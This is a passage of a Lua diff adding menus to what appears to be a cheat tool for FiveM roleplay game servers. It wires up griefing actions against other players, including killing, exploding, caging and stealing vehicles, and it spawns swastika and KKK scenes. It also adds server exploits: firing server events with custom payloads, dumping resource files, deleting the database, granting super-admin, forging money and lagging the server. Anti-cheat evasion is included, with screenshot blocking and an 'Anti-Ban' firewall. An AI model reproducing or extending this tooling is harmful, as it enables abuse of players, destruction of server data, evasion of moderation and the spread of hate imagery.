+        LF.items.attachObject = Add(onlineTab, Selector("Object",
+            (function()
+                local labels = {}
+                for i = 1, #LF_ATTACH_OBJECTS do labels[i] = LF_ATTACH_OBJECTS[i][1] end
+                return labels
+            end)(), 1))
+        Add(onlineTab, Action("Attach Object", function()
+            local entry = LF_ATTACH_OBJECTS[LF.items.attachObject.selected or 1]
+            if entry then LF.AttachObject(entry[2]) end
+        end))
+        Add(onlineTab, Action("Detach Objects", function()
+            LF.ClearTracked(LF.attachedObjects)
+            LFNotify("Attached objects cleared", LF_COLORS.green)
+        end))
+
+        Add(onlineTab, Sep("Hitman Config"))
+        LF.items.hitMethod = Add(onlineTab, Selector("Hit Method",
+            { "Walk Up", "Suicide Bombing", "Drive By", "Fly By" }, 1))
+        LF.items.hitMethod.onClick = function(index)
+            LF.hitmanConfig.method = index
+        end
+        LF.items.hitPed = Add(onlineTab, Selector("Hitman Ped",
+            LF.HitmanPedLabels(), 1))
+        LF.items.hitPed.onClick = function(index)
+            LF.hitmanConfig.ped = index
+        end
+        LF.items.hitWeapon = Add(onlineTab, Selector("Hitman Weapon",
+            LFWeaponLabels(), 3))
+        LF.items.hitWeapon.onClick = function(index)
+            LF.hitmanConfig.weapon = index
+        end
+        LF.items.hitAccuracy = Add(onlineTab, Slider("Hitman Accuracy", 75, 0, 100, 1,
+            function(value) LF.hitmanConfig.accuracy = value end))
+        LF.items.hitGod = Add(onlineTab, Toggle("Hitman God", true, function(value)
+            LF.hitmanConfig.god = value
+            return value
+        end))
+        LF.items.hitExplode = Add(onlineTab, Toggle("Hitman Explodes", false, function(value)
+            LF.hitmanConfig.explode = value
+            return value
+        end))
+        Add(onlineTab, Action("Send Hit", function()
+            LF.SendHit()
+        end))
+        Add(onlineTab, Action("Stop Hitmen", function()
+            LF.ClearHitmen()
+            LFNotify("Hitmen cleared", LF_COLORS.green)
+        end))
+
+        Add(onlineTab, Sep("Mass Objects"))
+        Add(onlineTab, Action("Mass Cage", function()
+            LF.MassCage()
+        end))
+        Add(onlineTab, Action("Mass Swastika", function()
+            LF.MassSwastika()
+        end))
+        Add(onlineTab, Action("KKK Scene", function()
+            LF.KkkScene()
+        end))
+        Add(onlineTab, Action("Mass KKK", function()
+            LF.MassKkk()
+        end))
+
+        Add(miscTab, Sep("Wardrobe"))
+        Add(miscTab, Action("Clone Selected Outfit", function()
+            LFRunMenuAction("ActionCopyAppearance", true)
+        end))
+        Add(miscTab, Action("Random Outfit", function()
+            LFRunMenuAction("ActionRandomOutfit", false)
+        end))
+        Add(miscTab, Action("Kyler Sunset", function() LFApplyPreset("kyler") end))
+        Add(miscTab, Action("Chad Sunset", function() LFApplyPreset("chad") end))
+        Add(miscTab, Action("Arjun", function() LFApplyPreset("arjun") end))
+        Add(miscTab, Action("Preset Outfit 1", function() LF.ApplyOutfit(1) end))
+        Add(miscTab, Action("Preset Outfit 2", function() LF.ApplyOutfit(2) end))
+        Add(miscTab, Action("Preset Outfit 3", function() LF.ApplyOutfit(3) end))
+        Add(miscTab, Action("Default Ped", function() LF.ApplyDefaultPed() end))
+        LF.items.model = Add(miscTab, Selector("Model", LFModelLabels(), 1))
+        Add(miscTab, Action("Apply Model", function()
+            local entry = LF_MODELS[LF.items.model.selected or 1]
+            if entry then LFSetModel(entry[2]) end
+        end))
+
+        Add(miscTab, Sep("Freecam"))
+        Add(miscTab, Action("Freecam", function()
+            local canonical = LFFindRow("Player", "Movement", "Freecam")
+            if canonical and type(canonical.onClick) == "function" then
+                local ok = LFActivateRow("Player", "Movement", "Freecam")
+                if ok ~= nil then
+                    LF.freecam = not LF.freecam
+                    LF.freecamMode = "row"
+                    LFNotify(LF.freecam and "Freecam enabled" or "Freecam disabled",
+                        LF.freecam and LF_COLORS.green or LF_COLORS.grey)
+                    return
+                end
+            end
+            if type(ST) == "table" and type(ST.toggleFreecam) == "function" then
+                local ok = pcall(ST.toggleFreecam)
+                if ok then
+                    LF.freecam = not LF.freecam
+                    LF.freecamMode = "st"
+                    LFNotify(LF.freecam and "Freecam enabled" or "Freecam disabled",
+                        LF.freecam and LF_COLORS.green or LF_COLORS.grey)
+                else
+                    LFNotify("Freecam failed", LF_COLORS.red)
+                end
+            else
+                LFNotify("Freecam unavailable", LF_COLORS.red)
+            end
+        end))
+        Add(miscTab, Toggle("Noclip", false, function()
+            if type(ST) == "table" and type(ST.toggleNoclip) == "function" then
+                local ok = pcall(ST.toggleNoclip)
+                if ok then
+                    LF.noclip = not LF.noclip
+                    LF.noclipMode = "st"
+                    Menu.__vgdLfNoclip = LF.noclip
+                    LFNotify(LF.noclip and "Noclip enabled" or "Noclip disabled",
+                        LF.noclip and LF_COLORS.green or LF_COLORS.grey)
+                    return LF.noclip
+                end
+            end
+            LFNotify("Noclip unavailable", LF_COLORS.red)
+            return false
+        end))
+
+        Add(miscTab, Sep("Server Events"))
+        Add(miscTab, Action("Scan Events", LFScanEvents))
+        LF.items.eventSelect = Add(miscTab, Selector("Event", { "Scan events first" }, 1))
+        Add(miscTab, Action("Send Event", function()
+            LFSendSelectedEvent(nil)
+        end))
+        Add(miscTab, Action("Send with Payload", function()
+            if type(Menu.OpenInput) == "function" then
+                Menu.OpenInput("Event Payload", "Payload string", function(text)
+                    LFSendSelectedEvent(tostring(text or ""))
+                end)
+            end
+        end))
+
+        Add(miscTab, Sep("World"))
+        Add(miscTab, Toggle("Always Bright", false, function(value)
+            return LF.SetWorldBright(value)
+        end))
+        Add(miscTab, Toggle("No Rain", false, function(value)
+            return LF.SetNoRain(value)
+        end))
+        Add(miscTab, Toggle("Force Minimap", false, function(value)
+            return LF.SetForceMinimap(value)
+        end))
+
+        Add(miscTab, Sep("Utility"))
+        Add(miscTab, Action("Open Key", function()
+            Menu.SelectingKey = true
+            if type(Menu.GetKeyName) == "function" then
+                Menu.SelectedKeyName = Menu.GetKeyName(Menu.SelectedKey or 0x31)
+            end
+            LFNotify("Press a key; Enter confirms, Esc cancels", LF_COLORS.blue)
+        end))
+        Add(miscTab, Action("Reset Lumia Features", LFReset))
+
+        Add(serverTab, Sep("Trigger Discovery"))
+        Add(serverTab, Action("Scan Server Triggers", function()
+            LF.ScanServerTriggers()
+        end))
+        Add(serverTab, Action("Trigger Status", function()
+            LF.TriggerStatus()
+        end))
+
+        Add(serverTab, Sep("Resource Dumper"))
+        Add(serverTab, Action("Refresh Resources", function()
+            LF.DumpRefreshResources()
+        end))
+        LF.items.dumpResource = Add(serverTab,
+            Selector("Resource", { "Refresh first" }, 1))
+        Add(serverTab, Action("List Resource Files", function()
+            LF.DumpResourceFiles()
+        end))
+        LF.items.dumpFile = Add(serverTab,
+            Selector("File", { "List files first" }, 1))
+        Add(serverTab, Action("Dump File", function()
+            LF.DumpFile()
+        end))
+        Add(serverTab, Action("Server Info", function()
+            LF.DumpServerInfo()
+        end))
+
+        Add(serverTab, Sep("UD Trigger"))
+        Add(serverTab, Action("Send UD Trigger", function()
+            LF.InputChain({
+                { "UD Trigger", "Server event name" },
+                { "UD Trigger", "Payload (optional)" },
+            }, function(values)
+                LF.SendUDTrigger(tostring(values[1] or ""),
+                    tostring(values[2] or ""))
+            end)
+        end))
+
+        Add(serverTab, Sep("Laggers"))
+        Add(serverTab, Toggle("Server Lagger (Vehicle)", false, function(value)
+            return LF.SetServerLagVehicle(value)
+        end))
+        Add(serverTab, Toggle("Server Lagger (Animal)", false, function(value)
+            return LF.SetServerLagAnimal(value)
+        end))
+
+        Add(serverTab, Sep("Fun Triggers"))
+        Add(serverTab, Action("Refill Food and Water", function()
+            LF.RefillStatus()
+        end))
+        Add(serverTab, Action("Message Spammer (Everyone)", function()
+            LF.SpamMessages()
+        end))
+        Add(serverTab, Action("Send Bill (Everyone)", function()
+            LF.SendBills()
+        end))
+        Add(serverTab, Action("Jail (Specific / All)", function()
+            LF.JailPrompt()
+        end))
+        Add(serverTab, Action("Un-Jail (Yourself)", function()
+            LF.UnjailSelf()
+        end))
+        Add(serverTab, Action("Community Service (Specific / All)", function()
+            LF.CommunityPrompt()
+        end))
+        Add(serverTab, Action("Finish Community Service", function()
+            LF.FinishCommunity()
+        end))
+        Add(serverTab, Action("Add All Driving Licenses", function()
+            LF.AddLicenses()
+        end))
+        Add(serverTab, Action("Spam Twitter", function()
+            LF.SpamTwitter()
+        end))
+        Add(serverTab, Action("Carry Everyone", function()
+            LF.CarryEveryone()
+        end))
+        Add(serverTab, Action("Take Everyone Hostage", function()
+            LF.HostageEveryone()
+        end))
+
+        Add(serverTab, Sep("Money Triggers"))
+        Add(serverTab, Action("Remove Money", function()
+            LF.RemoveMoney()
+        end))
+        Add(serverTab, Action("Give Money (Trucker)", function()
+            LF.GiveJobMoney("truckerjob_pay", "Trucker")
+        end))
+        Add(serverTab, Action("Give Money (Postal)", function()
+            LF.GiveJobMoney("gopostal_pay", "Postal")
+        end))
+        Add(serverTab, Action("Give Money (Garbage)", function()
+            LF.GiveJobMoney("garbagejob_pay", "Garbage")
+        end))
+        Add(serverTab, Action("Give Money (Vangelico)", function()
+            LF.VangelicoMoney()
+        end))
+        Add(serverTab, Action("Wash Dirty Money", function()
+            LF.WashMoney()
+        end))
+        Add(serverTab, Action("Spawn Free Car", function()
+            LF.SpawnFreeCar()
+        end))
+        Add(serverTab, Action("Set Cash DB", function()
+            LF.SetCashDB()
+        end))
+        Add(serverTab, Action("Set Bank DB", function()
+            LF.SetBankDB()
+        end))
+
+        Add(serverTab, Sep("Database"))
+        Add(serverTab, Action("Delete Database", function()
+            LF.DeleteDatabase()
+        end))
+        Add(serverTab, Action("Set Player Super Admin", function()
+            LF.SetSuperAdmin()
+        end))
+        Add(serverTab, Action("Set Player Job", function()
+            LF.SetPlayerJob()
+        end))
+
+        Add(serverTab, Sep("Drug Triggers"))
+        Add(serverTab, Action("Harvest Coke", function() LF.DrugAction("coke_field") end))
+        Add(serverTab, Action("Process Coke", function() LF.DrugAction("coke_process") end))
+        Add(serverTab, Action("Sell Coke", function() LF.DrugAction("coke_sell") end))
+        Add(serverTab, Action("Harvest Meth", function() LF.DrugAction("meth_field") end))
+        Add(serverTab, Action("Process Meth", function() LF.DrugAction("meth_process") end))
+        Add(serverTab, Action("Sell Meth", function() LF.DrugAction("meth_sell") end))
+        Add(serverTab, Action("Harvest Weed", function() LF.DrugAction("weed_field") end))
+        Add(serverTab, Action("Process Weed", function() LF.DrugAction("weed_process") end))
+        Add(serverTab, Action("Sell Weed", function() LF.DrugAction("weed_sell") end))
+        Add(serverTab, Action("Harvest Opium", function() LF.DrugAction("opium_field") end))
+        Add(serverTab, Action("Process Opium", function() LF.DrugAction("opium_process") end))
+        Add(serverTab, Action("Sell Opium", function() LF.DrugAction("opium_sell") end))
+        Add(serverTab, Action("Stop All Actions", function()
+            LF.StopDrugs()
+        end))
+
+        Add(serverTab, Sep("VRP Triggers"))
+        Add(serverTab, Action("Ban Player (VRP)", function()
+            LF.VrpBan()
+        end))
+        Add(serverTab, Action("Give Car (VRP)", function()
+            LF.VrpGiveCar()
+        end))
+
+        Add(onlineTab, Sep("Player Control"))
+        LF.items.extraTalkSpectated = Add(onlineTab,
+            Toggle("Talk with Spectated Player", false, function(value)
+                if value then
+                    if LF.ExtraTargetPed() == 0 then return false end
+                    local sid = tonumber(Menu.SelectedPlayer)
+                    if not sid then return false end
+                    if type(VC) ~= "table"
+                        or type(VC.setPrivate) ~= "function" then
+                        LFNotify("Voice module unavailable", LF_COLORS.red)
+                        return false
+                    end
+                    local ok = VC.setPrivate(sid)
+                    if not ok then
+                        LFNotify("Voice target refused", LF_COLORS.red)
+                    end
+                    return ok
+                end
+                if type(VC) == "table"
+                    and type(VC.clearPrivate) == "function" then
+                    pcall(VC.clearPrivate)
+                end
+                return false
+            end, true))
+
+        LF.items.extraBringLocally = Add(onlineTab,
+            Toggle("Bring Locally", false, function(value)
+                if value and LF.ExtraTargetPed() == 0 then return false end
+                X.bringLocal = value and true or false
+                return X.bringLocal
+            end, true))
+
+        Add(onlineTab, Action("Force Anim Locally", function()
+            LFArmBlockAC(6000)
+            LF.ForceAnim()
+        end))
+        Menu.VgdPorterToggle = function(value)
+            return LF.ExtraSetAttach("carry", value)
+        end
+        LF.items.extraAttachCarry = LFFindRow("Online", "Troll", "Porter")
+        LF.items.extraAttachDrag = Add(onlineTab,
+            Toggle("Drag Blame", false, function(value)
+                return LF.ExtraSetAttach("drag", value)
+            end, true))
+
+        Add(onlineTab, Sep("Player Impact"))
+        Add(onlineTab, Action("Black Hole On Player", function()
+            LFArmBlockAC(12000)
+            LF.BlackHole()
+        end))
+        Add(onlineTab, Action("Force Fall", function()
+            LFArmBlockAC(6000)
+            LF.ForceFall()
+        end))
+        Add(onlineTab, Action("Clone Player", function()
+            LFArmBlockAC(8000)
+            LF.CloneTarget()
+        end))
+        Add(onlineTab, Action("Bring Player", function()
+            LFArmBlockAC(8000)
+            LF.BringTarget()
+        end))
+        Add(onlineTab, Action("Spawn Ped Attack", function()
+            LFArmBlockAC(10000)
+            LF.SpawnPedAttack()
+        end))
+        Add(onlineTab, Action("Spawn Clown", function()
+            LFArmBlockAC(8000)
+            LF.SpawnClown()
+        end))
+        Add(onlineTab, Action("Stuck Player", function()
+            LFArmBlockAC(8000)
+            LF.StuckTarget()
+        end))
+        Add(onlineTab, Action("Glitch Player", function()
+            LFArmBlockAC(8000)
+            LF.GlitchTarget()
+        end))
+        Add(onlineTab, Action("Particle Storm", function()
+            LFArmBlockAC(8000)
+            LF.ParticleStorm()
+        end))
+        LF.items.extraSoundSpam = Add(onlineTab,
+            Toggle("Sound Spam", false, function(value)
+                if value and LF.ExtraTargetPed() == 0 then return false end
+                X.soundSpam = value and true or false
+                return X.soundSpam
+            end, true))
+        LF.items.extraBurn = Add(onlineTab,
+            Toggle("Burn Player", false, function(value)
+                if value and LF.ExtraTargetPed() == 0 then return false end
+                X.burn = value and true or false
+                return X.burn
+            end, true))
+        Add(onlineTab, Action("Vehicle Rain", function()
+            LFArmBlockAC(12000)
+            LF.VehicleRain()
+        end))
+        Add(onlineTab, Action("Ram Player", function()
+            LFArmBlockAC(12000)
+            LF.RamTarget()
+        end))
+        Add(onlineTab, Action("Crush Player", function()
+            LFArmBlockAC(12000)
+            LF.CrushTarget()
+        end))
+        Add(onlineTab, Action("Asteroid Attack", function()
+            LFArmBlockAC(12000)
+            LF.AsteroidAttack()
+        end))
+        Add(onlineTab, Action("Drop Parachute", function()
+            LFArmBlockAC(6000)
+            LF.DropParachute()
+        end))
+        Add(onlineTab, Action("Delete All Parachutes", function()
+            LFArmBlockAC(3000)
+            LF.DeleteParachutes()
+        end))
+        Add(onlineTab, Action("Parachute Glitch", function()
+            LFArmBlockAC(8000)
+            LF.ParachuteGlitch()
+        end))
+        Add(onlineTab, Action("Explode Heli On Player", function()
+            LFArmBlockAC(12000)
+            LF.ExplodeHeli()
+        end))
+        Add(onlineTab, Action("Kill Player", function()
+            LFArmBlockAC(6000)
+            LF.KillTarget()
+        end))
+        Add(onlineTab, Action("Kick Player [AtlanticRP]", function()
+            LFArmBlockAC(6000)
+            LF.KickAtlantic()
+        end))
+
+        Add(onlineTab, Sep("Vehicle Impact"))
+        Add(onlineTab, Action("Send Vehicle to Ocean", function()
+            LFArmBlockAC(8000)
+            LF.SendVehicleToOcean()
+        end))
+        Add(onlineTab, Action("Kick Player From Vehicle", function()
+            LFArmBlockAC(8000)
+            LF.KickVehicle()
+        end))
+        Add(onlineTab, Action("NPC Hijack", function()
+            LFArmBlockAC(10000)
+            LF.NpcHijack()
+        end))
+        Add(onlineTab, Action("Copy Plate", function()
+            LFArmBlockAC(3000)
+            LF.CopyPlate()
+        end))
+        Add(onlineTab, Action("Steal Player Vehicle", function()
+            LFArmBlockAC(8000)
+            LF.StealTargetVehicle()
+        end))
+        Add(onlineTab, Action("Delete Player Vehicle", function()
+            LFArmBlockAC(8000)
+            LF.DeleteTargetVehicle()
+        end))
+        Add(onlineTab, Action("Break Wheels", function()
+            LFArmBlockAC(6000)
+            LF.BreakWheels()
+        end))
+        Add(onlineTab, Action("Burst All Tires", function()
+            LFArmBlockAC(6000)
+            LF.BurstAllTires()
+        end))
+        Add(onlineTab, Action("Launch Player Vehicle", function()
+            LFArmBlockAC(6000)
+            LF.LaunchVehicle()
+        end))
+        Add(onlineTab, Action("Explode Player Vehicle", function()
+            LFArmBlockAC(8000)
+            LF.ExplodeTargetVehicle()
+        end))
+
+        local bulkTab = { name = "Bulk", items = {} }
+        Add(bulkTab, Sep("Selection"))
+        Add(bulkTab, Action("Select All Players", function()
+            local list = {}
+            local players = GetActivePlayers() or {}
+            for i = 1, #players do
+                local id = GetPlayerServerId(players[i])
+                if type(id) == "number" then list[#list + 1] = id end
+            end
+            Menu.SelectedPlayers = list
+            if #list > 0 then
+                Menu.SelectedPlayer = list[1]
+                if type(Menu.__vgdSetSelectedPlayer) == "function" then
+                    pcall(Menu.__vgdSetSelectedPlayer, list[1], "bulk select")
+                end
+            end
+            LFNotify(("Selected %d player(s)"):format(#list), LF_COLORS.green)
+        end))
+        Add(bulkTab, Action("Clear Player Selection", function()
+            Menu.SelectedPlayers = {}
+            Menu.SelectedPlayer = nil
+            if type(Menu.__vgdResetTargetFeatures) == "function" then
+                pcall(Menu.__vgdResetTargetFeatures, "bulk clear")
+            end
+            LFNotify("Player selection cleared", LF_COLORS.green)
+        end))
+
+        Add(bulkTab, Sep("Bulk Damage"))
+        Add(bulkTab, Action("Explode All", function()
+            LFArmBlockAC(8000)
+            LF.ExtraMass(function(ped)
+                local coords = GetEntityCoords(ped)
+                pcall(AddExplosion, coords.x, coords.y, coords.z + 0.2,
+                    2, 1000.0, true, false, 0.0)
+            end)
+        end))
+        Add(bulkTab, Action("Taze All", function()
+            LFArmBlockAC(8000)
+            LF.ExtraMass(function(ped)
+                LF.ExtraShootAt(ped, "WEAPON_STUNGUN", 0.0, true)
+            end)
+        end))
+        Add(bulkTab, Action("Ragdoll All", function()
+            LF.ExtraMass(function(ped)
+                pcall(SetPedToRagdoll, ped, 6000, 6000, 0, true, true, false)
+            end)
+        end))
+        Add(bulkTab, Action("Launch All", function()
+            LFArmBlockAC(8000)
+            LF.ExtraMass(function(ped)
+                pcall(SetEntityVelocity, ped, 0.0, 0.0, 22.0)
+                pcall(ApplyForceToEntity, ped, 1, 0.0, 0.0, 18.0,
+                    0.0, 0.0, 0.0, 0, false, true, true, false, true)
+            end)
+        end))
+        Add(bulkTab, Action("Cage All", function()
+            LF.ExtraMass(function(ped) LF.CagePed(ped) end)
+        end))
+
+        Add(bulkTab, Sep("Bulk Vehicles"))
+        Add(bulkTab, Action("Delete All Vehicles", function()
+            LF.ExtraMass(function(ped)
+                local veh = LF.ExtraVehicle(ped)
+                if veh ~= 0 then
+                    LF.ExtraControl(veh)
+                    LF.DeleteEntity(veh)
+                end
+            end)
+        end))
+        Add(bulkTab, Action("Burst All Tires", function()
+            LF.ExtraMass(function(ped)
+                local veh = LF.ExtraVehicle(ped)
+                if veh ~= 0 then
+                    LF.ExtraControl(veh)
+                    for wheel = 0, 5 do
+                        pcall(SetVehicleTyreBurst, veh, wheel, true, 1000.0)
+                    end
+                end
+            end)
+        end))
+        Add(bulkTab, Action("Ocean All Vehicles", function()
+            LF.ExtraMass(function(ped)
+                local veh = LF.ExtraVehicle(ped)
+                if veh ~= 0 then
+                    LF.ExtraControl(veh)
+                    pcall(SetEntityCoords, veh, 0.0, 0.0, -100.0,
+                        false, false, false, false)
+                    pcall(SetEntityVelocity, veh, 0.0, 0.0, -20.0)
+                end
+            end)
+        end))
+        Add(bulkTab, Action("Kick All From Vehicles", function()
+            LF.ExtraMass(function(ped)
+                local veh = LF.ExtraVehicle(ped)
+                if veh ~= 0 then
+                    pcall(TaskLeaveVehicle, ped, veh, 0)
+                    pcall(SetPedCanBeDraggedOut, ped, true)
+                end
+            end)
+        end))
+        Add(bulkTab, Action("Launch All Vehicles", function()
+            LFArmBlockAC(8000)
+            LF.ExtraMass(function(ped)
+                local veh = LF.ExtraVehicle(ped)
+                if veh ~= 0 then
+                    LF.ExtraControl(veh)
+                    pcall(SetEntityVelocity, veh, 0.0, 0.0, 32.0)
+                    pcall(ApplyForceToEntity, veh, 1, 0.0, 0.0, 35.0,
+                        0.0, 0.0, 0.0, 0, false, true, true, false, true)
+                end
+            end)
+        end))
+        Add(bulkTab, Action("Explode All Vehicles", function()
+            LFArmBlockAC(8000)
+            LF.ExtraMass(function(ped)
+                local veh = LF.ExtraVehicle(ped)
+                if veh ~= 0 then
+                    LF.ExtraControl(veh)
+                    local coords = GetEntityCoords(veh)
+                    pcall(NetworkExplodeVehicle, veh, true, true, false)
+                    pcall(AddExplosion, coords.x, coords.y, coords.z + 0.2,
+                        7, 5.0, true, false, 1.0)
+                end
+            end)
+        end))
+
+        Add(bulkTab, Sep("Bulk Utility"))
+        Add(bulkTab, Action("Clone All Players", function()
+            LF.ExtraMass(function(ped)
+                local coords = GetEntityCoords(ped)
+                local copy = 0
+                if type(ClonePed) == "function" then
+                    local ok, value = pcall(ClonePed, ped,
+                        GetEntityHeading(ped), true, false)
+                    if ok then copy = value end
+                end
+                if not copy or copy == 0 then
+                    local model = GetEntityModel(ped)
+                    if LFLoadModel(model) then
+                        local heading = GetEntityHeading(ped)
+                        copy = CreatePed(4, model, coords.x, coords.y, coords.z,
+                            heading, false, false)
+                        SetModelAsNoLongerNeeded(model)
+                    end
+                end
+                if copy and copy ~= 0 then
+                    SetEntityAsMissionEntity(copy, true, true)
+                    LF.ExtraTrack(copy, 20000)
+                end
+            end)
+        end))
+        Add(bulkTab, Action("Bring All Locally", function()
+            local me = PlayerPedId()
+            local coords = GetEntityCoords(me)
+            LF.ExtraMass(function(ped)
+                pcall(SetEntityCoords, ped, coords.x, coords.y, coords.z,
+                    false, false, false, false)
+            end)
+        end))
+        Add(bulkTab, Action("Freeze All", function()
+            LF.ExtraMass(function(ped)
+                pcall(FreezeEntityPosition, ped, true)
+                pcall(SetPedCanRagdoll, ped, false)
+            end)
+        end))
+        Add(bulkTab, Action("Unfreeze All", function()
+            LF.ExtraMass(function(ped)
+                pcall(FreezeEntityPosition, ped, false)
+                pcall(SetPedCanRagdoll, ped, true)
+            end)
+        end))
+        Add(bulkTab, Action("Stop All Extra Loops", function()
+            LF.ExtraReleaseExtra()
+            local rows = {
+                "extraBringLocally", "extraBurn", "extraSoundSpam",
+                "extraTalkSpectated", "extraRemotePed",
+                "extraAttachCarry", "extraAttachDrag",
+            }
+            for i = 1, #rows do
+                local row = LF.items[rows[i]]
+                if type(row) == "table" then row.value = false end
+            end
+            LFNotify("Extra loops stopped", LF_COLORS.green)
+        end))
+
+        -- Protection rows live in the base Settings > Protection tab. The
+        -- Lumia page no longer owns a Protection tab; this block appends the
+        -- same rows to the base tab after installProtection() has built it.
+        local settingsCategory = nil
+        for _, candidate in ipairs(Menu.Categories or {}) do
+            if candidate.name == "Settings" then
+                settingsCategory = candidate
+                break
+            end
+        end
+        if not settingsCategory then
+            settingsCategory = addCategory({
+                name = "Settings", hasTabs = true, tabs = {},
+            })
+        end
+        local protectionTab = nil
+        if settingsCategory then
+            settingsCategory.tabs = settingsCategory.tabs or {}
+            for _, candidate in ipairs(settingsCategory.tabs) do
+                if candidate.name == "Protection" then
+                    protectionTab = candidate
+                    break
+                end
+            end
+            if not protectionTab then
+                protectionTab = { name = "Protection", items = {} }
+                settingsCategory.tabs[#settingsCategory.tabs + 1] = protectionTab
+            end
+        end
+        if not protectionTab then
+            protectionTab = { name = "Protection", items = {} }
+        end
+        Add(protectionTab, Sep("Inbound"))
+        LF.items.extraAntiBan = Add(protectionTab,
+            Toggle("Anti-Ban", A.flags.firewall, function(value)
+                if type(A) ~= "table" or type(A.setFirewall) ~= "function" then
+                    LFNotify("Firewall unavailable", LF_COLORS.red)
+                    return false
+                end
+                return A.setFirewall(value)
+            end))
+        LF.ExtraSetBlockScreenshots(true)
+        LF.items.extraBlockScreens = Add(protectionTab,
+            Toggle("Block Screenshots", true, function(value)
+                return LF.ExtraSetBlockScreenshots(value)
+            end))
+        LF.items.extraFakeDead = Add(protectionTab,
+            Toggle("Fake Dead", X.fakeDead, function(value)
+                X.fakeDead = value and true or false
+                X.fakeDeadAt = 0
+                if not value then
+                    local ped = PlayerPedId()
+                    if LFIsPed(ped) then pcall(ClearPedTasks, ped) end
+                end
+                return X.fakeDead
+            end))
+        LF.items.extraAntiBring = Add(protectionTab,
+            Toggle("Anti-Bring", X.antiBring, function(value)
+                X.antiBring = value and true or false
+                X.antiBringPos = nil
+                return X.antiBring
+            end))
+        LF.items.extraAntiNew = Add(protectionTab,
+            Toggle("Anti New Player Bypass",
+                type(CU) == "table" and type(CU.isActive) == "function"
+                and CU.isActive() or false,
+                function(value)
+                if type(CU) ~= "table" then
+                    LFNotify("Combat unlock unavailable", LF_COLORS.red)
+                    return false
+                end
+                if value then
+                    if type(CU.arm) == "function" then return CU.arm() end
+                    return false
+                end
+                if type(CU.stop) == "function" then
+                    pcall(CU.stop, "operator")
+                end
+                return false
+            end))
+        LF.items.extraAntiComs = Add(protectionTab,
+            Toggle("Anti Coms", X.antiComs, function(value)
+                X.antiComs = value and true or false
+                if value then pcall(EnableAllControlActions, 0) end
+                return X.antiComs
+            end))
+        LF.items.extraAntiAim = Add(protectionTab,
+            Toggle("Anti Aim", X.antiAim, function(value)
+                X.antiAim = value and true or false
+                local ped = PlayerPedId()
+                if LFIsPed(ped) then
+                    pcall(SetPedConfigFlag, ped, 423, X.antiAim)
+                end
+                return X.antiAim
+            end))
+        LF.items.extraAntiFire = Add(protectionTab,
+            Toggle("Anti Fire", X.antiFire, function(value)
+                X.antiFire = value and true or false
+                if not value then
+                    local ped = PlayerPedId()
+                    if LFIsPed(ped) then pcall(StopEntityFire, ped) end
+                end
+                return X.antiFire
+            end))
+        LF.items.extraAntiParticles = Add(protectionTab,
+            Toggle("Anti-Particles", A.flags.antiParticles, function(value)
+                if type(A) ~= "table" or type(A.setAntiParticles) ~= "function" then
+                    LFNotify("Particle guard unavailable", LF_COLORS.red)
+                    return false
+                end
+                return A.setAntiParticles(value)
+            end))
+        LF.items.extraAntiCage = Add(protectionTab,
+            Toggle("Anti-Cage", A.flags.antiCage, function(value)
+                if type(A) ~= "table" or type(A.setAntiCage) ~= "function" then
+                    LFNotify("Cage guard unavailable", LF_COLORS.red)
+                    return false
+                end
+                return A.setAntiCage(value)
+            end))
+        LF.items.extraAntiClone = Add(protectionTab,
+            Toggle("Anti-Clone", A.flags.antiClone, function(value)
+                if type(A) ~= "table" or type(A.setAntiClone) ~= "function" then
+                    LFNotify("Clone guard unavailable", LF_COLORS.red)
+                    return false
+                end
+                return A.setAntiClone(value)
+            end))
+        LF.items.extraAntiObjects = Add(protectionTab,
+            Toggle("Anti-Crash Objects", A.flags.objectGuard, function(value)
+                if type(A) ~= "table" or type(A.setObjectGuard) ~= "function" then
+                    LFNotify("Object guard unavailable", LF_COLORS.red)
+                    return false
+                end
+                return A.setObjectGuard(value)
+            end))
+        LF.items.extraAntiTeleport = Add(protectionTab,
+            Toggle("Anti-Teleport (bounded)", A.flags.antiTeleport, function(value)
+                if type(A) ~= "table" or type(A.setAntiTeleport) ~= "function" then
+                    LFNotify("Teleport guard unavailable", LF_COLORS.red)
+                    return false
+                end
+                return A.setAntiTeleport(value)
+            end))
+        LF.items.extraKnownEvents = Add(protectionTab,
+            Toggle("Known Events", A.flags.knownEvents, function(value)
+                if type(A) ~= "table" or type(A.setKnownEvents) ~= "function" then
+                    LFNotify("Known-event filter unavailable", LF_COLORS.red)
+                    return false
+                end
+                return A.setKnownEvents(value)
+            end))
+        LF.items.extraAntiPunch = Add(protectionTab,
+            Toggle("Anti-Punch", X.antiPunch, function(value)
+                X.antiPunch = value and true or false
+                pcall(NetworkSetFriendlyFireOption, not X.antiPunch)
+                return X.antiPunch
+            end))
+        LF.items.extraAntiVdm = Add(protectionTab,
+            Toggle("Anti-VDM", X.antiVdmOn, function(value)
+                X.antiVdmOn = value and true or false
+                if not value then
+                    local ped = PlayerPedId()
+                    for veh in pairs(X.antiVdm) do
+                        pcall(SetEntityNoCollisionEntity, ped, veh, false)
+                        X.antiVdm[veh] = nil
+                    end
+                end
+                return X.antiVdmOn
+            end))
+
+        Menu.__vgdSyncExtraProtection = function()
+            local function set(key, value)
+                local row = LF.items[key]
+                if type(row) == "table" then row.value = value == true end
+            end
+            set("extraAntiBan", A.flags.firewall)
+            set("extraAntiParticles", A.flags.antiParticles)
+            set("extraAntiCage", A.flags.antiCage)
+            set("extraAntiClone", A.flags.antiClone)
+            set("extraAntiObjects", A.flags.objectGuard)
+            set("extraAntiTeleport", A.flags.antiTeleport)
+            set("extraKnownEvents", A.flags.knownEvents)
+            set("extraAntiNew", type(CU) == "table"
+                and type(CU.isActive) == "function" and CU.isActive())
+            set("extraAntiComs", X.antiComs)
+            set("extraAntiAim", X.antiAim)
+            set("extraAntiFire", X.antiFire)
+            set("extraAntiPunch", X.antiPunch)
+            set("extraAntiVdm", X.antiVdmOn)
+            set("extraAntiBring", X.antiBring)
+            set("extraFakeDead", X.fakeDead)
+        end
+
+        local managerTab = { name = "Managers", items = {} }
+        Add(managerTab, Sep("State Bags"))
+        Add(managerTab, Action("State Bag Manager", function()
+            local scope = "local"
+            if tonumber(Menu.SelectedPlayer) then scope = "selected" end
+            LF.ExtraDumpState(scope)
+        end))
+        Add(managerTab, Action("Global State Dump", function()
+            LF.ExtraDumpState("global")
+        end))
+        Add(managerTab, Action("Inspect State Bag", function()
+            LF.InputChain({
+                { "State Bag", "Scope: local / selected / global" },
+                { "State Bag", "Key" },
+            }, function(values)
+                local scope = tostring(values[1] or "local"):lower()
